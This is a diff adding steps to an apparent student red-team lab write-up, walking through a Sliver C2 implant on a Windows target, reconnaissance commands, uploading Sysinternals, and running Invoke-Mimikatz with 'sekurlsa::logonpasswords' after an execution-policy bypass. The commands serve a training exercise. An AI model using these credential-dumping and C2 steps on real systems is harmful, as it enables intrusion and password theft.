@@ -40,3 +40,62 @@ Deliverable 3:
 
 ![image](https://github.com/user-attachments/assets/125b7cfa-1bbe-464f-8420-c77af95fd4f3)
 
+Using "xfreerdp" we can rdp into the Windows machine with the information (admin or not) 
+
+Deliverable 4:
+
+![image](https://github.com/user-attachments/assets/c9175581-fcfc-4ad5-865f-87bdafa278fa)
+
+On the Kali machine start Sliver-server and Sliver-client and on the server start MTLS then back on the Windows machine run the implant from last time as administrator
+
+![image](https://github.com/user-attachments/assets/5f24043f-2292-40fc-bfd7-b3b0c0ba742a)
+
+Now that we're connected to the kali machine go back into sliver and run the commands `execute -o hostname` and `execute -o Net localgroup administrators`
+
+![image](https://github.com/user-attachments/assets/c576e448-058c-4f2a-b4d7-08929e6b22bd)
+
+Then we can run the command `execute -o powershell Get-MpComputerStatus`
+
+Deliverable 5:
+
+![image](https://github.com/user-attachments/assets/72c5de7c-43b2-48be-9470-1d719bdb3055)
+
+Now we need to download the Sysinternals to the Kali box which we can download here: https://learn.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite 
+
+Once they're downloaded we need to make sure they're copied into “/var/www/html/files/” Once they are we can upload this to the Windows machine with Sliver:
+
+![image](https://github.com/user-attachments/assets/e86b1416-3d46-442c-ab8a-dad53be22122)
+
+Deliverable 6:
+
+![image](https://github.com/user-attachments/assets/69c7beec-ab96-471e-bca6-207468437c4d)
+
+Now we will be simulating mimikatz.
+
+We start this in the Kali box using the command `git clone https://github.com/g4uss47/Invoke-Mimikatz`
+
+The output should look like this:
+
+![image](https://github.com/user-attachments/assets/a25891aa-6fcb-4d2f-9f56-089c46881a31)
+
+Back in the terminal running sliver-client use the `shell` command. The output should look like this:
+
+![image](https://github.com/user-attachments/assets/cba4a20d-2eeb-4776-b1e5-f55c8fb103f5)
+
+***
+# Method 2:
+
+If you don’t want Mimikatz to touch the disk of your target, you can use these commands:
+
+```
+Import-Module .\Invoke-Mimikatz.ps1
+Invoke-Mimikatz -Command "sekurlsa::logonpasswords"
+```
+Note: In order to get this to work I first had to run ` Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process` It wouldn't work until I did this.
+
+The output should look like this (Deliverable 7):
+
+![image](https://github.com/user-attachments/assets/4203eb72-aa7d-428d-aee2-01ce898a8d72)
+
+***
+# Execution, Exfiltration, and Impact
